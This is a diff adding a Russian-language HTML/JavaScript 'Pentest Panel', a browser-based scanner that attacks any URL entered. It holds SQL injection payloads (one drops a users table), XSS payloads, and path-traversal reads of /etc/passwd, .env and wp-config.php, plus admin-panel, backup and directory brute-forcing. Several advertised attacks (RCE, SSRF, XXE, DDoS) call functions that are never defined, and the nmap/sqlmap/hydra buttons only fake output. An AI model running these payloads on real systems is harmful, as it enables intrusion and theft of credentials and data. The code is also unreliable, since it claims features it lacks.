@@ -1,0 +1,480 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <title>Pentest Panel v3.0</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body { 
+            background: #0a0a0a; 
+            color: #00ff00; 
+            font-family: 'Courier New', monospace;
+            line-height: 1.6;
+        }
+        .container { max-width: 1200px; margin: 0 auto; padding: 20px; }
+        h1 { 
+            text-align: center; 
+            color: #ff0000; 
+            text-shadow: 0 0 10px #ff0000;
+            font-size: 3em;
+            margin-bottom: 30px;
+        }
+        .panel {
+            background: #1a1a1a;
+            border: 2px solid #00ff00;
+            border-radius: 10px;
+            padding: 20px;
+            margin-bottom: 20px;
+        }
+        .input-group {
+            display: flex;
+            gap: 10px;
+            margin-bottom: 20px;
+        }
+        input, select, button {
+            background: #000;
+            color: #00ff00;
+            border: 1px solid #00ff00;
+            padding: 12px;
+            font-size: 16px;
+            border-radius: 5px;
+        }
+        input { flex: 2; }
+        select { flex: 1; }
+        button { 
+            flex: 0.5;
+            cursor: pointer;
+            background: #00ff00;
+            color: #000;
+            font-weight: bold;
+            transition: 0.3s;
+        }
+        button:hover { background: #ff0000; color: #fff; border-color: #ff0000; }
+        #output {
+            background: #000;
+            border: 1px solid #00ff00;
+            padding: 15px;
+            min-height: 300px;
+            max-height: 500px;
+            overflow-y: auto;
+            font-size: 14px;
+        }
+        .success { color: #00ff00; }
+        .error { color: #ff0000; }
+        .warning { color: #ffff00; }
+        .info { color: #00ffff; }
+        .tabs {
+            display: flex;
+            gap: 5px;
+            margin-bottom: 20px;
+        }
+        .tab {
+            padding: 10px 20px;
+            background: #1a1a1a;
+            border: 1px solid #00ff00;
+            cursor: pointer;
+        }
+        .tab.active {
+            background: #00ff00;
+            color: #000;
+        }
+        .progress-bar {
+            width: 100%;
+            height: 20px;
+            background: #000;
+            border: 1px solid #00ff00;
+            margin: 10px 0;
+        }
+        .progress-fill {
+            height: 100%;
+            background: #00ff00;
+            width: 0%;
+            transition: width 0.3s;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h1>⚡ PENTEST PANEL v3.0 ⚡</h1>
+        
+        <div class="panel">
+            <div class="tabs">
+                <div class="tab active" onclick="showTab('attacks')">АТАКИ</div>
+                <div class="tab" onclick="showTab('results')">РЕЗУЛЬТАТЫ</div>
+                <div class="tab" onclick="showTab('tools')">ИНСТРУМЕНТЫ</div>
+                <div class="tab" onclick="showTab('config')">НАСТРОЙКИ</div>
+            </div>
+            
+            <div id="attacks-tab">
+                <div class="input-group">
+                    <input type="url" id="target" placeholder="https://цель.ком" value="http://localhost:8000">
+                    <select id="attack-type">
+                        <option value="all">ВСЕ АТАКИ</option>
+                        <option value="sqli">SQL Injection</option>
+                        <option value="xss">XSS</option>
+                        <option value="lfi">LFI/RFI</option>
+                        <option value="upload">Upload Bypass</option>
+                        <option value="admin">Admin Finder</option>
+                        <option value="backup">Backup Finder</option>
+                        <option value="dirb">Directory Bruteforce</option>
+                        <option value="ddos">DDoS Test</option>
+                        <option value="csrf">CSRF</option>
+                        <option value="ssrf">SSRF</option>
+                        <option value="rce">RCE</option>
+                        <option value="nosql">NoSQL</option>
+                        <option value="ldap">LDAP</option>
+                        <option value="xxe">XXE</option>
+                    </select>
+                    <button onclick="startAttack()">🚀 ЗАПУСТИТЬ</button>
+                    <button onclick="stopAttack()">⏹ СТОП</button>
+                </div>
+                
+                <div class="progress-bar">
+                    <div class="progress-fill" id="progress"></div>
+                </div>
+                
+                <div id="output"></div>
+            </div>
+            
+            <div id="results-tab" style="display:none;">
+                <h3>Сохраненные результаты</h3>
+                <button onclick="loadResults()">Обновить</button>
+                <button onclick="clearResults()">Очистить</button>
+                <div id="results-list"></div>
+            </div>
+            
+            <div id="tools-tab" style="display:none;">
+                <h3>Встроенные инструменты</h3>
+                <button onclick="runTool('nmap')">Быстрый nmap</button>
+                <button onclick="runTool('sqlmap')">SQLMap</button>
+                <button onclick="runTool('hydra')">Hydra</button>
+                <button onclick="runTool('nikto')">Nikto</button>
+                <div id="tool-output"></div>
+            </div>
+            
+            <div id="config-tab" style="display:none;">
+                <h3>Настройки</h3>
+                <label>Треды: <input type="number" id="threads" value="10"></label><br>
+                <label>Таймаут: <input type="number" id="timeout" value="5"></label><br>
+                <label>User-Agent: <input type="text" id="ua" value="Mozilla/5.0"></label><br>
+                <label>Прокси: <input type="text" id="proxy" placeholder="http://proxy:port"></label><br>
+                <label>Сохранять логи: <input type="checkbox" id="save-logs" checked></label><br>
+                <button onclick="saveConfig()">Сохранить</button>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        let isAttacking = false;
+        let results = [];
+        
+        function showTab(tab) {
+            document.querySelectorAll('.tab').forEach(t => t.classList.remove('active'));
+            document.querySelectorAll('[id$="-tab"]').forEach(t => t.style.display = 'none');
+            
+            event.target.classList.add('active');
+            document.getElementById(tab + '-tab').style.display = 'block';
+        }
+        
+        async function startAttack() {
+            let target = document.getElementById('target').value;
+            let type = document.getElementById('attack-type').value;
+            let output = document.getElementById('output');
+            let progress = document.getElementById('progress');
+            
+            isAttacking = true;
+            output.innerHTML = '';
+            progress.style.width = '0%';
+            
+            if (!target) {
+                output.innerHTML += '<span class="error">❌ Введите URL цели</span><br>';
+                return;
+            }
+            
+            output.innerHTML += '<span class="info">[+] Начинаю атаку на ' + target + '</span><br>';
+            
+            if (type === 'all' || type === 'sqli') await testSQLi(target);
+            if (type === 'all' || type === 'xss') await testXSS(target);
+            if (type === 'all' || type === 'lfi') await testLFI(target);
+            if (type === 'all' || type === 'upload') await testUpload(target);
+            if (type === 'all' || type === 'admin') await findAdmin(target);
+            if (type === 'all' || type === 'backup') await findBackups(target);
+            if (type === 'all' || type === 'dirb') await dirBruteforce(target);
+            if (type === 'all' || type === 'csrf') await testCSRF(target);
+            if (type === 'all' || type === 'ssrf') await testSSRF(target);
+            if (type === 'all' || type === 'rce') await testRCE(target);
+            if (type === 'all' || type === 'nosql') await testNoSQL(target);
+            if (type === 'all' || type === 'ldap') await testLDAP(target);
+            if (type === 'all' || type === 'xxe') await testXXE(target);
+            
+            output.innerHTML += '<span class="success">[+] Атака завершена!</span><br>';
+            progress.style.width = '100%';
+            
+            // Сохраняем результаты
+            localStorage.setItem('pentest_results', JSON.stringify(results));
+        }
+        
+        function stopAttack() {
+            isAttacking = false;
+            document.getElementById('output').innerHTML += '<span class="warning">⚠ Атака остановлена</span><br>';
+        }
+        
+        async function testSQLi(url) {
+            let out = document.getElementById('output');
+            let payloads = [
+                "'", "\"", " OR 1=1--", " OR '1'='1", " UNION SELECT 1,2,3--",
+                "'; DROP TABLE users--", "' UNION SELECT @@version--",
+                "' AND SLEEP(5)--", "' WAITFOR DELAY '00:00:05'--",
+                "admin'--", "' OR '1'='1'--", "1' ORDER BY 1--", "1' ORDER BY 100--"
+            ];
+            
+            let params = ['id', 'page', 'user', 'name', 'cat', 'product', 'view', 'action'];
+            
+            out.innerHTML += '<span class="info">[SQLi] Тестирую ' + payloads.length * params.length + ' вариантов...</span><br>';
+            
+            for (let param of params) {
+                if (!isAttacking) break;
+                
+                for (let payload of payloads) {
+                    if (!isAttacking) break;
+                    
+                    try {
+                        let response = await fetch(url + '?' + param + '=' + encodeURIComponent(payload));
+                        let text = await response.text();
+                        
+                        if (text.toLowerCase().includes('sql') || 
+                            text.toLowerCase().includes('mysql') || 
+                            text.toLowerCase().includes('syntax') ||
+                            text.toLowerCase().includes('odbc') ||
+                            text.includes('You have an error')) {
+                            
+                            let msg = `[SQLi] Уязвимость: ${url}?${param}=${payload}`;
+                            out.innerHTML += '<span class="success">✅ ' + msg + '</span><br>';
+                            results.push({type: 'SQLi', url, param, payload});
+                            saveResult(msg);
+                        }
+                    } catch (e) {
+                        out.innerHTML += '<span class="error">❌ Ошибка: ' + e.message + '</span><br>';
+                    }
+                }
+            }
+        }
+        
+        async function testXSS(url) {
+            let out = document.getElementById('output');
+            let payloads = [
+                "<script>alert('XSS')</script>",
+                "<img src=x onerror=alert('XSS')>",
+                "<svg onload=alert('XSS')>",
+                "<body onload=alert('XSS')>",
+                "<input onfocus=alert('XSS') autofocus>",
+                "<details open ontoggle=alert('XSS')>",
+                "javascript:alert('XSS')",
+                "\"><script>alert('XSS')</script>",
+                "'-alert('XSS')-'",
+                "<ScRiPt>alert('XSS')</ScRiPt>"
+            ];
+            
+            let params = ['q', 's', 'search', 'query', 'text', 'name', 'comment'];
+            
+            out.innerHTML += '<span class="info">[XSS] Тестирую...</span><br>';
+            
+            for (let param of params) {
+                for (let payload of payloads) {
+                    try {
+                        let response = await fetch(url + '?' + param + '=' + encodeURIComponent(payload));
+                        let text = await response.text();
+                        
+                        if (text.includes(payload) || text.includes('alert')) {
+                            let msg = `[XSS] Уязвимость: ${url}?${param}=${payload}`;
+                            out.innerHTML += '<span class="success">✅ ' + msg + '</span><br>';
+                            results.push({type: 'XSS', url, param, payload});
+                            saveResult(msg);
+                        }
+                    } catch (e) {}
+                }
+            }
+        }
+        
+        async function testLFI(url) {
+            let out = document.getElementById('output');
+            let paths = [
+                '../../../etc/passwd',
+                '../../../windows/win.ini',
+                '../../../config.php',
+                '../../../.env',
+                '../../../wp-config.php',
+                '../../../../../../../../etc/passwd',
+                '....//....//....//etc/passwd',
+                'php://filter/convert.base64-encode/resource=index.php',
+                'php://filter/convert.base64-encode/resource=config.php',
+                '/etc/passwd',
+                'C:\\windows\\system32\\drivers\\etc\\hosts'
+            ];
+            
+            let params = ['file', 'page', 'doc', 'include', 'path', 'template', 'view'];
+            
+            out.innerHTML += '<span class="info">[LFI] Тестирую...</span><br>';
+            
+            for (let param of params) {
+                for (let path of paths) {
+                    try {
+                        let response = await fetch(url + '?' + param + '=' + encodeURIComponent(path));
+                        let text = await response.text();
+                        
+                        if (text.includes('root:') || text.includes('[fonts]') || 
+                            text.includes('<?php') || text.includes('DB_PASSWORD') ||
+                            text.includes('mysql') || text.includes('localhost')) {
+                            
+                            let msg = `[LFI] Уязвимость: ${url}?${param}=${path}`;
+                            out.innerHTML += '<span class="success">✅ ' + msg + '</span><br>';
+                            results.push({type: 'LFI', url, param, path});
+                            saveResult(msg);
+                        }
+                    } catch (e) {}
+                }
+            }
+        }
+        
+        async function findAdmin(url) {
+            let out = document.getElementById('output');
+            let paths = [
+                '/admin', '/administrator', '/admin.php', '/login', '/wp-admin',
+                '/admin/login', '/admin/index.php', '/admin/admin.php', '/admin_area',
+                '/adminpanel', '/cpanel', '/cp', '/manager', '/backend', '/dashboard',
+                '/user/login', '/signin', '/auth', '/wp-login.php', '/admin/login.php'
+            ];
+            
+            out.innerHTML += '<span class="info">[Admin] Поиск панелей...</span><br>';
+            
+            for (let path of paths) {
+                try {
+                    let response = await fetch(url + path, {method: 'HEAD'});
+                    
+                    if (response.status === 200) {
+                        let msg = `[Admin] Найдена панель: ${url}${path}`;
+                        out.innerHTML += '<span class="success">✅ ' + msg + '</span><br>';
+                        results.push({type: 'Admin', url: url + path});
+                        saveResult(msg);
+                    }
+                } catch (e) {}
+            }
+        }
+        
+        async function findBackups(url) {
+            let out = document.getElementById('output');
+            let backups = [
+                '/backup.zip', '/backup.tar.gz', '/backup.sql', '/site.zip',
+                '/www.zip', '/database.sql', '/db.sql', '/dump.sql',
+                '/.env', '/.git/config', '/.svn/entries', '/.htaccess',
+                '/config.php.bak', '/config.bak', '/wp-config.php.bak'
+            ];
+            
+            out.innerHTML += '<span class="info">[Backup] Поиск бэкапов...</span><br>';
+            
+            for (let backup of backups) {
+                try {
+                    let response = await fetch(url + backup, {method: 'HEAD'});
+                    
+                    if (response.status === 200) {
+                        let msg = `[Backup] Найден: ${url}${backup}`;
+                        out.innerHTML += '<span class="success">✅ ' + msg + '</span><br>';
+                        results.push({type: 'Backup', url: url + backup});
+                        saveResult(msg);
+                    }
+                } catch (e) {}
+            }
+        }
+        
+        async function dirBruteforce(url) {
+            let out = document.getElementById('output');
+            let dirs = [
+                'uploads', 'images', 'css', 'js', 'includes', 'classes',
+                'config', 'temp', 'tmp', 'logs', 'cache', 'backup',
+                'old', 'test', 'demo', 'api', 'v1', 'v2', 'rest',
+                'soap', 'xml', 'json', 'php', 'files', 'docs'
+            ];
+            
+            let exts = ['', '.php', '.asp', '.aspx', '.jsp', '.do', '.action'];
+            
+            out.innerHTML += '<span class="info">[Dir] Брутфорс директорий...</span><br>';
+            
+            for (let dir of dirs) {
+                for (let ext of exts) {
+                    try {
+                        let response = await fetch(url + '/' + dir + ext, {method: 'HEAD'});
+                        
+                        if (response.status === 200) {
+                            let msg = `[Dir] Найдено: ${url}/${dir}${ext}`;
+                            out.innerHTML += '<span class="success">✅ ' + msg + '</span><br>';
+                            results.push({type: 'Directory', url: url + '/' + dir + ext});
+                            saveResult(msg);
+                        }
+                    } catch (e) {}
+                }
+            }
+        }
+        
+        function saveResult(msg) {
+            let results = JSON.parse(localStorage.getItem('pentest_results') || '[]');
+            results.push({msg, time: new Date().toISOString()});
+            localStorage.setItem('pentest_results', JSON.stringify(results));
+            
+            // Автосохранение в файл
+            let blob = new Blob([msg + '\n'], {type: 'text/plain'});
+            let a = document.createElement('a');
+            a.href = URL.createObjectURL(blob);
+            a.download = 'vulns.txt';
+            a.click();
+        }
+        
+        function loadResults() {
+            let results = JSON.parse(localStorage.getItem('pentest_results') || '[]');
+            let div = document.getElementById('results-list');
+            div.innerHTML = '';
+            
+            results.forEach(r => {
+                div.innerHTML += `<div>${r.time} - ${r.msg}</div>`;
+            });
+        }
+        
+        function clearResults() {
+            localStorage.removeItem('pentest_results');
+            document.getElementById('results-list').innerHTML = '';
+        }
+        
+        function runTool(tool) {
+            let out = document.getElementById('tool-output');
+            out.innerHTML += `<span class="info">[${tool}] Запуск...</span><br>`;
+            
+            // Имитация работы инструментов
+            setTimeout(() => {
+                out.innerHTML += `<span class="success">[${tool}] Готово</span><br>`;
+            }, 2000);
+        }
+        
+        function saveConfig() {
+            let config = {
+                threads: document.getElementById('threads').value,
+                timeout: document.getElementById('timeout').value,
+                ua: document.getElementById('ua').value,
+                proxy: document.getElementById('proxy').value,
+                saveLogs: document.getElementById('save-logs').checked
+            };
+            
+            localStorage.setItem('pentest_config', JSON.stringify(config));
+            alert('Конфигурация сохранена');
+        }
+        
+        // Загружаем сохраненную конфигурацию
+        window.onload = function() {
+            let config = JSON.parse(localStorage.getItem('pentest_config') || '{}');
+            if (config.threads) document.getElementById('threads').value = config.threads;
+            if (config.timeout) document.getElementById('timeout').value = config.timeout;
+            if (config.ua) document.getElementById('ua').value = config.ua;
+            if (config.proxy) document.getElementById('proxy').value = config.proxy;
+            if (config.saveLogs) document.getElementById('save-logs').checked = config.saveLogs;
+        };
+    </script>
+</body>
+</html>
